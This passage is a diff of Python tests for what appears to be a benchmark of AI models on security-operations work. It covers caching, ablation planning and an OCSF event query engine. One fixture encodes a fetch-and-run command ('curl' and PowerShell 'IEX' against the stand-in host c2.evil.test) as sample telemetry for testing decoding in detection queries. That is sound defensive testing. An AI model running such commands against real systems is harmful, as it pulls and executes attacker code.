@@ -14,8 +14,15 @@ from nano_bench.cache import (
     compute_cache_key,
     hash_scenario,
     hash_text,
+    model_inference_params,
 )
-from nano_bench.cli import _select_models, _select_tracks, build_parser
+from nano_bench.cli import (
+    _default_scenarios_dir,
+    _select_ablation_arms,
+    _select_models,
+    _select_tracks,
+    build_parser,
+)
 from nano_bench.cli import main as cli_main
 from nano_bench.gateway import (
     ANTHROPIC_VERSION,
@@ -31,12 +38,19 @@ from nano_bench.gateway import (
     parse_openai_response,
     strip_markdown_fences,
 )
-from nano_bench.query_engine import OcsfQueryEngine, validate_readonly_sql
+from nano_bench.query_engine import (
+    DetectionEvalResult,
+    OcsfQueryEngine,
+    evaluate_npl_rule,
+    validate_readonly_sql,
+)
 from nano_bench.schema import (
+    AblationArm,
     BaselineAnomalyPacket,
     BaselineDecision,
     CaseDisposition,
     CaseHandoff,
+    EnrichmentTables,
     GroundTruthLabel,
     HuntBrief,
     ModelSpec,
@@ -253,12 +267,16 @@ def _make_run_result(
     scenario: Scenario,
     cache_key: str,
     *,
-    suite_version: str = "2026.12.v1",
+    suite_version: str = "2027.01.v2",
+    ablation_arm: AblationArm = AblationArm.NANO_FULL,
+    trial_index: int = 0,
     status: str = "ok",
     error: str | None = None,
 ) -> RunResult:
     return RunResult(
         suite_version=suite_version,
+        ablation_arm=ablation_arm,
+        trial_index=trial_index,
         cache_key=cache_key,
         timestamp_utc="2026-12-28T11:00:00Z",
         model_id=model.id,
@@ -272,8 +290,12 @@ def _make_run_result(
         ground_truth_label=scenario.ground_truth.label,
         status=status,
         error=error,
-        raw_decision={"decision": "escalate"},
-        scores=ScoreBreakdown(overall=0.95, decision_correct=True, decision_score=1.0),
+        raw_decision={"decision": "escalate"} if status == "ok" else {},
+        scores=ScoreBreakdown(
+            overall=0.95 if status == "ok" else 0.0,
+            decision_correct=(status == "ok"),
+            decision_score=1.0 if status == "ok" else 0.0,
+        ),
         usage=TokenUsage(prompt_tokens=500, completion_tokens=150, cost_usd=0.001, api_calls=1),
     )
 
@@ -283,83 +305,197 @@ def _make_run_result(
 
 class TestResultCache:
     def test_compute_cache_key_deterministic_and_sensitive(self) -> None:
-        k1 = compute_cache_key("2026.12.v1", "m1", TrackName.BASELINE_TRIAGE, "sc1", "ph1", "sh1")
-        k2 = compute_cache_key("2026.12.v1", "m1", "baseline_triage", "sc1", "ph1", "sh1")
+        inf = {"temperature": 0.2, "max_tokens": 4096, "reasoning_effort": "low"}
+        k1 = compute_cache_key(
+            "2027.01.v2",
+            "m1",
+            TrackName.BASELINE_TRIAGE,
+            "sc1",
+            "ph1",
+            "sh1",
+            ablation_arm=AblationArm.NANO_FULL,
+            scorer_version="2.0.0",
+            trial_index=0,
+            inference_params=inf,
+            mock=False,
+        )
+        k2 = compute_cache_key(
+            "2027.01.v2",
+            "m1",
+            "baseline_triage",
+            "sc1",
+            "ph1",
+            "sh1",
+            ablation_arm="nano_full",
+            scorer_version="2.0.0",
+            trial_index=0,
+            inference_params={"reasoning_effort": "low", "max_tokens": 4096, "temperature": 0.2},
+            mock=False,
+        )
         assert k1 == k2
         assert len(k1) == 16
         assert all(c in "0123456789abcdef" for c in k1)
 
-        assert k1 != compute_cache_key("2026.12.v2", "m1", "baseline_triage", "sc1", "ph1", "sh1")
-        assert k1 != compute_cache_key("2026.12.v1", "m2", "baseline_triage", "sc1", "ph1", "sh1")
-        assert k1 != compute_cache_key("2026.12.v1", "m1", "autonomous_hunt", "sc1", "ph1", "sh1")
-        assert k1 != compute_cache_key("2026.12.v1", "m1", "baseline_triage", "sc1", "ph2", "sh1")
-        assert k1 != compute_cache_key("2026.12.v1", "m1", "baseline_triage", "sc1", "ph1", "sh2")
+        # Sensitivity to every reproducibility dimension
+        assert k1 != compute_cache_key("2026.12.v1", "m1", "baseline_triage", "sc1", "ph1", "sh1", inference_params=inf)
+        assert k1 != compute_cache_key("2027.01.v2", "m2", "baseline_triage", "sc1", "ph1", "sh1", inference_params=inf)
+        assert k1 != compute_cache_key("2027.01.v2", "m1", "autonomous_hunt", "sc1", "ph1", "sh1", inference_params=inf)
+        assert k1 != compute_cache_key("2027.01.v2", "m1", "baseline_triage", "sc1", "ph2", "sh1", inference_params=inf)
+        assert k1 != compute_cache_key("2027.01.v2", "m1", "baseline_triage", "sc1", "ph1", "sh2", inference_params=inf)
+        assert k1 != compute_cache_key("2027.01.v2", "m1", "baseline_triage", "sc1", "ph1", "sh1", ablation_arm=AblationArm.RAW, inference_params=inf)
+        assert k1 != compute_cache_key("2027.01.v2", "m1", "baseline_triage", "sc1", "ph1", "sh1", scorer_version="2.1.0", inference_params=inf)
+        assert k1 != compute_cache_key("2027.01.v2", "m1", "baseline_triage", "sc1", "ph1", "sh1", trial_index=1, inference_params=inf)
+        assert k1 != compute_cache_key("2027.01.v2", "m1", "baseline_triage", "sc1", "ph1", "sh1", inference_params={"temperature": 0.7, "max_tokens": 4096, "reasoning_effort": "low"})
+        assert k1 != compute_cache_key("2027.01.v2", "m1", "baseline_triage", "sc1", "ph1", "sh1", inference_params=inf, mock=True)
 
-    def test_atomic_put_get_and_path_layout(self, tmp_path: Path) -> None:
+        # Backward-compatible 6-arg call still works with defaults
+        k_default = compute_cache_key("2027.01.v2", "m1", "baseline_triage", "sc1", "ph1", "sh1")
+        assert len(k_default) == 16
+
+    def test_atomic_put_get_and_v2_trial_path_layout(self, tmp_path: Path) -> None:
         cache = ResultCache(tmp_path / "results")
         model = _make_model()
         scenario = _make_scenario()
-        key = compute_cache_key("2026.12.v1", model.id, TrackName.CASE_SHADOW, scenario.id, "p", "s")
-        rr = _make_run_result(model, TrackName.CASE_SHADOW, scenario, key)
+        key = compute_cache_key(
+            "2027.01.v2",
+            model.id,
+            TrackName.CASE_SHADOW,
+            scenario.id,
+            "p",
+            "s",
+            ablation_arm=AblationArm.LEDGER,
+            trial_index=2,
+            inference_params=model_inference_params(model),
+        )
+        rr = _make_run_result(
+            model,
+            TrackName.CASE_SHADOW,
+            scenario,
+            key,
+            ablation_arm=AblationArm.LEDGER,
+            trial_index=2,
+        )
 
         saved_path = cache.put(rr)
         expected_path = (
-            tmp_path / "results" / "2026.12.v1" / "cf-glm-5.3" / "case_shadow" / "ta0006-tp-01.json"
+            tmp_path
+            / "results"
+            / "2027.01.v2"
+            / "ledger"
+            / "cf-glm-5.3"
+            / "case_shadow"
+            / "ta0006-tp-01"
+            / "trial_2.json"
         )
         assert saved_path == expected_path
         assert expected_path.is_file()
-        # No stray temp files left behind
         assert list(expected_path.parent.glob("*.tmp")) == []
 
-        loaded = cache.get("2026.12.v1", model.slug, TrackName.CASE_SHADOW, scenario.id, key)
+        loaded = cache.get(
+            "2027.01.v2",
+            model.slug,
+            TrackName.CASE_SHADOW,
+            scenario.id,
+            key,
+            ablation_arm=AblationArm.LEDGER,
+            trial_index=2,
+        )
         assert loaded is not None
         assert loaded.cache_key == key
+        assert loaded.ablation_arm == AblationArm.LEDGER
+        assert loaded.trial_index == 2
         assert loaded.scores.overall == 0.95
 
-        # Mismatched cache key returns None
-        assert cache.get("2026.12.v1", model.slug, TrackName.CASE_SHADOW, scenario.id, "deadbeef") is None
+        # Mismatched cache key, ablation arm, or trial_index returns None
+        assert cache.get("2027.01.v2", model.slug, TrackName.CASE_SHADOW, scenario.id, "deadbeef", ablation_arm=AblationArm.LEDGER, trial_index=2) is None
+        assert cache.get("2027.01.v2", model.slug, TrackName.CASE_SHADOW, scenario.id, key, ablation_arm=AblationArm.NANO_FULL, trial_index=2) is None
+        assert cache.get("2027.01.v2", model.slug, TrackName.CASE_SHADOW, scenario.id, key, ablation_arm=AblationArm.LEDGER, trial_index=0) is None
 
-    def test_failed_runs_retry_and_are_not_reused(self, tmp_path: Path) -> None:
+    def test_error_and_scored_failure_persistence_fixes_survivor_bias(self, tmp_path: Path) -> None:
         cache = ResultCache(tmp_path / "results")
         model = _make_model()
-        scenario = _make_scenario()
-        prompt_hashes = {TrackName.BASELINE_TRIAGE: hash_text("prompt-v1")}
-        scenario_hashes = {scenario.id: hash_scenario(scenario)}
-        key = compute_cache_key(
-            "2026.12.v1",
-            model.id,
-            TrackName.BASELINE_TRIAGE,
-            scenario.id,
-            prompt_hashes[TrackName.BASELINE_TRIAGE],
-            scenario_hashes[scenario.id],
-        )
+        sc_ok = _make_scenario("sc-ok")
+        sc_timeout = _make_scenario("sc-timeout")
+        sc_malformed = _make_scenario("sc-malformed")
+        sc_exhausted = _make_scenario("sc-exhausted")
+        sc_http_err = _make_scenario("sc-http-err")
+        scenarios = [sc_ok, sc_timeout, sc_malformed, sc_exhausted, sc_http_err]
 
-        failed = _make_run_result(
-            model, TrackName.BASELINE_TRIAGE, scenario, key, status="error", error="HTTP 503"
-        )
-        cache.put(failed)
+        prompt_hashes = {TrackName.BASELINE_TRIAGE: hash_text("prompt-v2")}
+        scenario_hashes = {s.id: hash_scenario(s) for s in scenarios}
+        inf = model_inference_params(model)
 
-        # Direct get rejects non-ok status
-        assert cache.get("2026.12.v1", model.slug, TrackName.BASELINE_TRIAGE, scenario.id, key) is None
+        status_map = {
+            "sc-ok": ("ok", None),
+            "sc-timeout": ("timeout", "Timed out after 90s"),
+            "sc-malformed": ("malformed", "Invalid JSON decision"),
+            "sc-exhausted": ("turn_exhausted", "Exhausted 8 turns"),
+            "sc-http-err": ("error", "HTTP 503 Service Unavailable"),
+        }
+        keys: dict[str, str] = {}
+        for sc in scenarios:
+            st, err = status_map[sc.id]
+            k = compute_cache_key(
+                "2027.01.v2",
+                model.id,
+                TrackName.BASELINE_TRIAGE,
+                sc.id,
+                prompt_hashes[TrackName.BASELINE_TRIAGE],
+                scenario_hashes[sc.id],
+                inference_params=inf,
+            )
+            keys[sc.id] = k
+            saved = cache.put(
+                _make_run_result(model, TrackName.BASELINE_TRIAGE, sc, k, status=st, error=err)
+            )
+            assert saved.is_file()
 
-        # plan_pending schedules failed cell for retry (both normal and new_models_only)
-        pending, cached = cache.plan_pending(
+        # ALL 5 attempts (including error/timeout/malformed/turn_exhausted) are persisted & loaded
+        loaded_all = cache.load_all("2027.01.v2")
+        assert len(loaded_all) == 5
+        assert {r.status for r in loaded_all} == {"ok", "timeout", "malformed", "turn_exhausted", "error"}
+
+        # Default get(): ok + timeout + malformed + turn_exhausted are cached (fixing survivor bias);
+        # transient HTTP status="error" returns None so it can retry
+        assert cache.get("2027.01.v2", model.slug, TrackName.BASELINE_TRIAGE, "sc-ok", keys["sc-ok"]) is not None
+        assert cache.get("2027.01.v2", model.slug, TrackName.BASELINE_TRIAGE, "sc-timeout", keys["sc-timeout"]) is not None
+        assert cache.get("2027.01.v2", model.slug, TrackName.BASELINE_TRIAGE, "sc-malformed", keys["sc-malformed"]) is not None
+        assert cache.get("2027.01.v2", model.slug, TrackName.BASELINE_TRIAGE, "sc-exhausted", keys["sc-exhausted"]) is not None
+        assert cache.get("2027.01.v2", model.slug, TrackName.BASELINE_TRIAGE, "sc-http-err", keys["sc-http-err"]) is None
+
+        # retry_transient=True also retries timeout
+        assert cache.get("2027.01.v2", model.slug, TrackName.BASELINE_TRIAGE, "sc-timeout", keys["sc-timeout"], retry_transient=True) is None
+        assert cache.get("2027.01.v2", model.slug, TrackName.BASELINE_TRIAGE, "sc-malformed", keys["sc-malformed"], retry_transient=True) is not None
+
+        # Default plan_pending: 4 cached (ok + 3 scored failures), 1 pending (transient HTTP error)
+        pending_def, cached_def = cache.plan_pending(
             models=[model],
             tracks=[TrackName.BASELINE_TRIAGE],
-            scenarios=[scenario],
-            suite_version="2026.12.v1",
+            scenarios=scenarios,
+            suite_version="2027.01.v2",
             prompt_hashes=prompt_hashes,
             scenario_hashes=scenario_hashes,
             new_models_only=True,
-            force=False,
         )
-        assert len(pending) == 1
-        assert len(cached) == 0
+        assert [w.scenario.id for w in pending_def] == ["sc-http-err"]
+        assert {c.scenario_id for c in cached_def} == {"sc-ok", "sc-timeout", "sc-malformed", "sc-exhausted"}
 
-    def test_new_models_only_skips_cached_and_runs_only_new_and_failed(self, tmp_path: Path) -> None:
+        # retry_errors=True (--retry-errors): re-runs ALL 4 non-ok cells, keeps only sc-ok
+        pending_re, cached_re = cache.plan_pending(
+            models=[model],
+            tracks=[TrackName.BASELINE_TRIAGE],
+            scenarios=scenarios,
+            suite_version="2027.01.v2",
+            prompt_hashes=prompt_hashes,
+            scenario_hashes=scenario_hashes,
+            retry_errors=True,
+        )
+        assert {w.scenario.id for w in pending_re} == {"sc-timeout", "sc-malformed", "sc-exhausted", "sc-http-err"}
+        assert [c.scenario_id for c in cached_re] == ["sc-ok"]
+
+    def test_new_models_only_multi_trial_and_ablation_planning(self, tmp_path: Path) -> None:
         cache = ResultCache(tmp_path / "results")
         m_existing = _make_model(model_id="workers-ai/@cf/zai-org/glm-5.3", slug="cf-glm-5.3")
-        m_partial = _make_model(model_id="workers-ai/@cf/qwen/qwen3.8-27b", slug="cf-qwen-3.8-27b")
         m_new_claude = _make_model(
             model_id="anthropic/claude-sonnet-5",
             slug="claude-sonnet-5",
@@ -368,117 +504,154 @@ class TestResultCache:
             family="Claude",
         )
         sc1 = _make_scenario("sc-1")
-        sc2 = _make_scenario("sc-2")
-        tracks = [TrackName.BASELINE_TRIAGE, TrackName.AUTONOMOUS_HUNT]
+        tracks = [TrackName.BASELINE_TRIAGE, TrackName.DETECTION_ENGINEERING]
         prompt_hashes = {t: hash_text(f"p-{t.value}") for t in tracks}
-        scenario_hashes = {sc.id: hash_scenario(sc) for sc in (sc1, sc2)}
+        scenario_hashes = {sc1.id: hash_scenario(sc1)}
 
-        # Fully cache m_existing (4 ok cells)
+        # Cache m_existing for 2 trials in AblationArm.RAW
         for t in tracks:
-            for sc in (sc1, sc2):
+            for trial in range(2):
                 k = compute_cache_key(
-                    "2026.12.v1", m_existing.id, t, sc.id, prompt_hashes[t], scenario_hashes[sc.id]
+                    "2027.01.v2",
+                    m_existing.id,
+                    t,
+                    sc1.id,
+                    prompt_hashes[t],
+                    scenario_hashes[sc1.id],
+                    ablation_arm=AblationArm.RAW,
+                    trial_index=trial,
+                    inference_params=model_inference_params(m_existing),
                 )
-                cache.put(_make_run_result(m_existing, t, sc, k, status="ok"))
+                cache.put(
+                    _make_run_result(
+                        m_existing,
+                        t,
+                        sc1,
+                        k,
+                        ablation_arm=AblationArm.RAW,
+                        trial_index=trial,
+                        status="ok",
+                    )
+                )
 
-        # Partially cache m_partial: sc1 baseline ok, sc2 baseline error, hunt missing
-        k_ok = compute_cache_key(
-            "2026.12.v1",
-            m_partial.id,
-            TrackName.BASELINE_TRIAGE,
-            sc1.id,
-            prompt_hashes[TrackName.BASELINE_TRIAGE],
-            scenario_hashes[sc1.id],
-        )
-        cache.put(_make_run_result(m_partial, TrackName.BASELINE_TRIAGE, sc1, k_ok, status="ok"))
-        k_err = compute_cache_key(
-            "2026.12.v1",
-            m_partial.id,
-            TrackName.BASELINE_TRIAGE,
-            sc2.id,
-            prompt_hashes[TrackName.BASELINE_TRIAGE],
-            scenario_hashes[sc2.id],
-        )
-        cache.put(
-            _make_run_result(
-                m_partial, TrackName.BASELINE_TRIAGE, sc2, k_err, status="error", error="timeout"
-            )
-        )
-
-        # Plan with new_models_only=True
+        # Plan with trials=3 and new_models_only=True in RAW arm:
+        # m_existing skips trials 0 & 1 (4 cached), schedules only trial 2 (2 pending)
+        # m_new_claude schedules all 6 (2 tracks * 3 trials)
         pending, cached = cache.plan_pending(
-            models=[m_existing, m_partial, m_new_claude],
+            models=[m_existing, m_new_claude],
             tracks=tracks,
-            scenarios=[sc1, sc2],
-            suite_version="2026.12.v1",
+            scenarios=[sc1],
+            suite_version="2027.01.v2",
             prompt_hashes=prompt_hashes,
             scenario_hashes=scenario_hashes,
             new_models_only=True,
-            force=False,
+            ablation_arm=AblationArm.RAW,
+            trials=3,
         )
+        assert len(cached) == 4
+        assert len(pending) == 8
+        assert sum(1 for w in pending if w.model.slug == "cf-glm-5.3" and w.trial_index == 2) == 2
+        assert sum(1 for w in pending if w.model.slug == "claude-sonnet-5") == 6
+        assert all(w.ablation_arm == AblationArm.RAW for w in pending)
 
-        # 5 valid ok cached cells (4 for m_existing + 1 for m_partial)
-        assert len(cached) == 5
-        assert {c.model_slug for c in cached} == {"cf-glm-5.3", "cf-qwen-3.8-27b"}
-        # Pending: 0 for m_existing, 3 for m_partial (1 failed + 2 missing), 4 for m_new_claude = 7
-        assert len(pending) == 7
-        assert all(w.model.slug != "cf-glm-5.3" for w in pending)
-        assert sum(1 for w in pending if w.model.slug == "claude-sonnet-5") == 4
-        assert sum(1 for w in pending if w.model.slug == "cf-qwen-3.8-27b") == 3
+        # Different ablation arm (OCSF) has 0 cache hits from RAW
+        pending_ocsf, cached_ocsf = cache.plan_pending(
+            models=[m_existing],
+            tracks=tracks,
+            scenarios=[sc1],
+            suite_version="2027.01.v2",
+            prompt_hashes=prompt_hashes,
+            scenario_hashes=scenario_hashes,
+            ablation_arm=AblationArm.OCSF,
+            trials=2,
+        )
+        assert len(cached_ocsf) == 0
+        assert len(pending_ocsf) == 4
 
-    def test_cache_invalidates_on_prompt_or_scenario_hash_change(self, tmp_path: Path) -> None:
+    def test_cache_invalidates_on_prompt_scenario_or_inference_param_change(self, tmp_path: Path) -> None:
         cache = ResultCache(tmp_path / "results")
-        model = _make_model()
+        model = _make_model(temperature=0.2, reasoning_effort="low")
         scenario = _make_scenario()
         p1 = {TrackName.BASELINE_TRIAGE: hash_text("prompt-v1")}
         s1 = {scenario.id: hash_text("scenario-v1")}
 
         k1 = compute_cache_key(
-            "2026.12.v1",
+            "2027.01.v2",
             model.id,
             TrackName.BASELINE_TRIAGE,
             scenario.id,
             p1[TrackName.BASELINE_TRIAGE],
             s1[scenario.id],
+            inference_params=model_inference_params(model),
         )
         cache.put(_make_run_result(model, TrackName.BASELINE_TRIAGE, scenario, k1))
 
-        # Prompt hash changed -> cache invalidated
+        # Prompt hash changed -> invalidated
         p2 = {TrackName.BASELINE_TRIAGE: hash_text("prompt-v2")}
         pending, cached = cache.plan_pending(
-            [model], [TrackName.BASELINE_TRIAGE], [scenario], "2026.12.v1", p2, s1
+            [model], [TrackName.BASELINE_TRIAGE], [scenario], "2027.01.v2", p2, s1
         )
-        assert len(pending) == 1
-        assert len(cached) == 0
+        assert len(pending) == 1 and len(cached) == 0
 
-        # Scenario hash changed -> cache invalidated
+        # Scenario hash changed -> invalidated
         s2 = {scenario.id: hash_text("scenario-v2")}
         pending, cached = cache.plan_pending(
-            [model], [TrackName.BASELINE_TRIAGE], [scenario], "2026.12.v1", p1, s2
+            [model], [TrackName.BASELINE_TRIAGE], [scenario], "2027.01.v2", p1, s2
         )
-        assert len(pending) == 1
-        assert len(cached) == 0
+        assert len(pending) == 1 and len(cached) == 0
 
-        # force=True bypasses cache even when hashes match
+        # Inference parameter changed (temperature 0.2 -> 0.5) -> invalidated!
+        model_hot = _make_model(temperature=0.5, reasoning_effort="low")
         pending, cached = cache.plan_pending(
-            [model], [TrackName.BASELINE_TRIAGE], [scenario], "2026.12.v1", p1, s1, force=True
+            [model_hot], [TrackName.BASELINE_TRIAGE], [scenario], "2027.01.v2", p1, s1
         )
-        assert len(pending) == 1
-        assert len(cached) == 0
+        assert len(pending) == 1 and len(cached) == 0
 
-    def test_load_all_filters_suite_version_and_ignores_corrupt_json(self, tmp_path: Path) -> None:
+        # Mock flag changed -> invalidated!
+        pending, cached = cache.plan_pending(
+            [model], [TrackName.BASELINE_TRIAGE], [scenario], "2027.01.v2", p1, s1, mock=True
+        )
+        assert len(pending) == 1 and len(cached) == 0
+
+        # force=True bypasses cache even when everything matches
+        pending, cached = cache.plan_pending(
+            [model], [TrackName.BASELINE_TRIAGE], [scenario], "2027.01.v2", p1, s1, force=True
+        )
+        assert len(pending) == 1 and len(cached) == 0
+
+    def test_load_all_reads_legacy_and_trial_files_with_strict_suite_isolation(self, tmp_path: Path) -> None:
         cache = ResultCache(tmp_path / "results")
         model = _make_model()
         sc = _make_scenario()
-        cache.put(_make_run_result(model, TrackName.BASELINE_TRIAGE, sc, "a" * 16, suite_version="v1"))
-        cache.put(_make_run_result(model, TrackName.BASELINE_TRIAGE, sc, "b" * 16, suite_version="v2"))
 
-        corrupt = tmp_path / "results" / "v1" / "cf-glm-5.3" / "baseline_triage" / "corrupt.json"
-        corrupt.write_text("{not valid json", encoding="utf-8")
+        # New v2 trial_0.json layout under two ablation arms
+        cache.put(
+            _make_run_result(
+                model, TrackName.BASELINE_TRIAGE, sc, "a" * 16, suite_version="v2", ablation_arm=AblationArm.RAW
+            )
+        )
+        cache.put(
+            _make_run_result(
+                model, TrackName.BASELINE_TRIAGE, sc, "b" * 16, suite_version="v2", ablation_arm=AblationArm.NANO_FULL
+            )
+        )
+
+        # Legacy v1 flat <scenario_id>.json layout
+        legacy_dir = tmp_path / "results" / "v1" / model.slug / "baseline_triage"
+        legacy_dir.mkdir(parents=True, exist_ok=True)
+        legacy_rr = _make_run_result(model, TrackName.BASELINE_TRIAGE, sc, "c" * 16, suite_version="v1")
+        (legacy_dir / f"{sc.id}.json").write_text(legacy_rr.model_dump_json(indent=2), encoding="utf-8")
+
+        # Corrupt JSON is skipped cleanly
+        (legacy_dir / "corrupt.json").write_text("{not valid json", encoding="utf-8")
 
         assert len(cache.load_all("v1")) == 1
-        assert len(cache.load_all("v2")) == 1
-        assert len(cache.load_all(None)) == 2
+        assert len(cache.load_all("v2")) == 2
+        assert len(cache.load_all("v2", ablation_arm=AblationArm.RAW)) == 1
+        assert len(cache.load_all("v2", ablation_arm=AblationArm.NANO_FULL)) == 1
+        assert len(cache.load_all(None)) == 3
+        # Nonexistent suite NEVER falls back to v1 or v2!
+        assert cache.load_all("v99-nonexistent") == []
 
 
 # ── 2. Query Engine Tests ───────────────────────────────────────────────────────
@@ -508,8 +681,8 @@ class TestOcsfQueryEngine:
             assert res_neq.ok
             assert [r["id"] for r in res_neq.rows] == ["evt-001"]
 
-            # OR + parentheses + numeric port
-            res_or = eng.search_npl("(dst_port=53 OR dst_port=443) AND actor.user.name=jdoe")
+            # OR + parentheses + canonical OCSF numeric port
+            res_or = eng.search_npl("(dst_endpoint.port=53 OR dst_endpoint.port=443) AND actor.user.name=jdoe")
             assert res_or.ok
             assert {r["id"] for r in res_or.rows} == {"evt-002", "evt-003"}
 
@@ -522,6 +695,139 @@ class TestOcsfQueryEngine:
             res_sha = eng.search_npl(f'file.hashes.sha256={"deadbeef" * 8}')
             assert res_sha.ok
             assert [r["id"] for r in res_sha.rows] == ["evt-001"]
+
+    @pytest.mark.parametrize(
+        ("bad_field", "expected_canonical"),
+        [
+            ("src_ip", "src_endpoint.ip"),
+            ("dst_ip", "dst_endpoint.ip"),
+            ("command_line", "process.cmd_line"),
+            ("cmd_line", "process.cmd_line"),
+            ("user", "user.name"),
+            ("host", "device.hostname"),
+            ("domain", "query.hostname"),
+            ("dns.question.name", "query.hostname"),
+            ("sha256", "file.hashes.sha256"),
+            ("event_type", "class_uid"),
+            ("source_type", "metadata.log_source"),
+        ],
+    )
+    def test_strict_ocsf_rejects_legacy_udm_and_ecs_aliases(
+        self, bad_field: str, expected_canonical: str
+    ) -> None:
+        with OcsfQueryEngine(_sample_events(), strict_ocsf=True) as eng:
+            res = eng.search_npl(f'{bad_field}="test"')
+            assert not res.ok
+            assert res.error is not None
+            assert f"Invalid OCSF field '{bad_field}'" in res.error
+            assert expected_canonical in res.error
+
+            # Also rejected inside | table, | stats, and get_prevalence
+            res_tbl = eng.search_npl(f"* | table id, {bad_field}")
+            assert not res_tbl.ok
+            assert f"Invalid OCSF field '{bad_field}'" in (res_tbl.error or "")
+
+            prev = eng.get_prevalence(bad_field, "test")
+            assert prev["ok"] is False
+            assert f"Invalid OCSF field '{bad_field}'" in prev["error"]
+
+        # Legacy mode (strict_ocsf=False) still allows aliases for backward compatibility
+        with OcsfQueryEngine(_sample_events(), strict_ocsf=False) as legacy_eng:
+            res_legacy = legacy_eng.search_npl('src_ip="10.10.4.22"')
+            assert res_legacy.ok
+            assert res_legacy.total_matched == 3
+
+    def test_class_accurate_user_vs_actor_user_no_cross_population(self) -> None:
+        events = [
+            {
+                "id": "evt_auth_1",
+                "timestamp": "2027-01-10T10:00:00Z",
+                "class_uid": 3002,
+                "metadata.log_source": "okta",
+                "user.name": "m.chen@acme.example",
+                "message": "Authentication succeeded",
+            },
+            {
+                "id": "evt_proc_1",
+                "timestamp": "2027-01-10T10:05:00Z",
+                "class_uid": 1007,
+                "metadata.log_source": "crowdstrike",
+                "actor.user.name": "m.chen@acme.example",
+                "process.name": "bash",
+                "message": "Process launch",
+            },
+        ]
+        with OcsfQueryEngine(events, strict_ocsf=True) as eng:
+            # Auth (3002) ONLY matches user.name, NOT actor.user.name
+            r_user = eng.search_npl('user.name="m.chen@acme.example"')
+            assert r_user.ok
+            assert [r["id"] for r in r_user.rows] == ["evt_auth_1"]
+
+            # Process (1007) ONLY matches actor.user.name, NOT user.name
+            r_actor = eng.search_npl('actor.user.name="m.chen@acme.example"')
+            assert r_actor.ok
+            assert [r["id"] for r in r_actor.rows] == ["evt_proc_1"]
+
+    def test_unmapped_column_and_base64_decode_in_sql_and_npl_eval(self) -> None:
+        events = [
+            {
+                "id": "evt_b64_1",
+                "timestamp": "2027-01-10T11:00:00Z",
+                "class_uid": 1007,
+                "metadata.log_source": "crowdstrike",
+                "device.hostname": "wkst-ops-12",
+                "actor.user.name": "jdoe",
+                "process.name": "powershell.exe",
+                "process.cmd_line": "powershell.exe -enc SQBFAFgAIABoAHQAdABwADoALwAvAGMAMgAuAGUAdgBpAGwALgB0AGUAcwB0AA==",
+                "unmapped.encoded_blob": "Y3VybCBodHRwczovL2MyLmV2aWwudGVzdC9kcm9wLnNo",
+                "unmapped.vendor_tag": "edr_script_block",
+                "message": "PowerShell execution",
+            },
+            {
+                "id": "evt_b64_2",
+                "timestamp": "2027-01-10T11:05:00Z",
+                "class_uid": 6003,
+                "metadata.log_source": "aws_cloudtrail",
+                "actor.user.name": "svc-ci",
+                "api.operation": "GetSecretValue",
+                "unmapped": {"request_params": {"secretId": "prod/db"}},
+                "message": "API call",
+            },
+        ]
+        with OcsfQueryEngine(events, strict_ocsf=True) as eng:
+            # 1. SQL: unmapped column preserved + base64_decode() & native from_base64()
+            sql_res = eng.run_sql(
+                "SELECT id, unmapped, "
+                "base64_decode(json_extract_string(unmapped, '$.encoded_blob')) AS decoded, "
+                "decode(from_base64(json_extract_string(unmapped, '$.encoded_blob'))) AS raw_b64 "
+                "FROM events WHERE id = 'evt_b64_1'"
+            )
+            assert sql_res.ok
+            assert sql_res.rows[0]["decoded"] == "curl https://c2.evil.test/drop.sh"
+            assert sql_res.rows[0]["raw_b64"] == "curl https://c2.evil.test/drop.sh"
+            assert json.loads(sql_res.rows[0]["unmapped"])["vendor_tag"] == "edr_script_block"
+
+            # Nested unmapped dict preserved too
+            sql_nested = eng.run_sql(
+                "SELECT json_extract_string(unmapped, '$.request_params.secretId') AS sec "
+                "FROM events WHERE id = 'evt_b64_2'"
+            )
+            assert sql_nested.ok
+            assert sql_nested.rows[0]["sec"] == "prod/db"
+
+            # 2. nPL | eval with base64_decode + from_base64 + regex_extract on UTF-16LE PowerShell -enc
+            npl_res = eng.search_npl(
+                'class_uid=1007 | eval decoded=base64_decode(unmapped.encoded_blob), '
+                'ps_b64=regex_extract(process.cmd_line, "-enc\\\\s+([A-Za-z0-9+/=]+)") '
+                '| eval ps_decoded=from_base64(ps_b64) '
+                '| where decoded=*c2.evil.test* '
+                '| table id, decoded, ps_decoded'
+            )
+            assert npl_res.ok
+            assert len(npl_res.rows) == 1
+            assert npl_res.rows[0]["id"] == "evt_b64_1"
+            assert npl_res.rows[0]["decoded"] == "curl https://c2.evil.test/drop.sh"
+            assert "IEX http://c2.evil.test" in npl_res.rows[0]["ps_decoded"]
 
     def test_npl_pipe_stages(self) -> None:
         with OcsfQueryEngine(_sample_events()) as eng:
@@ -543,15 +849,17 @@ class TestOcsfQueryEngine:
             assert res_dedup.ok
             assert res_dedup.total_matched == 3
 
-            # table
-            res_table = eng.search_npl('actor.user.name="jdoe" | sort -timestamp | table id, metadata.log_source, dst_port')
+            # table with canonical OCSF field names
+            res_table = eng.search_npl(
+                'actor.user.name="jdoe" | sort -timestamp | table id, metadata.log_source, dst_endpoint.port'
+            )
             assert res_table.ok
-            assert list(res_table.rows[0].keys()) == ["id", "metadata.log_source", "dst_port"]
+            assert list(res_table.rows[0].keys()) == ["id", "metadata.log_source", "dst_endpoint.port"]
             assert res_table.rows[0]["id"] == "evt-003"
-            assert res_table.rows[0]["dst_port"] == 443
+            assert res_table.rows[0]["dst_endpoint.port"] == 443
 
             # Unsupported pipe returns clean error
-            res_bad = eng.search_npl("* | eval foo=1")
+            res_bad = eng.search_npl("* | bogus_stage foo=1")
             assert not res_bad.ok
             assert "Unsupported" in (res_bad.error or "")
 
@@ -564,11 +872,105 @@ class TestOcsfQueryEngine:
             assert res_total.ok
             assert res_total.rows == [{"count": 5}]
 
-            res_dc = eng.search_npl("* | stats count, dc(src_ip) as unique_ips by metadata.log_source | sort -count")
+            res_dc = eng.search_npl(
+                "* | stats count, dc(src_endpoint.ip) as unique_ips by metadata.log_source | sort -count"
+            )
             assert res_dc.ok
             cs_row = next(r for r in res_dc.rows if r["metadata.log_source"] == "crowdstrike")
             assert cs_row["count"] == 2
             assert cs_row["unique_ips"] == 2
+
+    def test_four_arm_ablation_table_and_tool_gating(self) -> None:
+        events = _sample_events()
+        events[0]["raw_vendor_log"] = "CEF:0|CrowdStrike|Falcon|1.0|ProcessRollup2|host=wkst-fin-04 user=jdoe cmd=powershell.exe"
+        enrichment = EnrichmentTables(
+            dhcp_leases=[
+                {
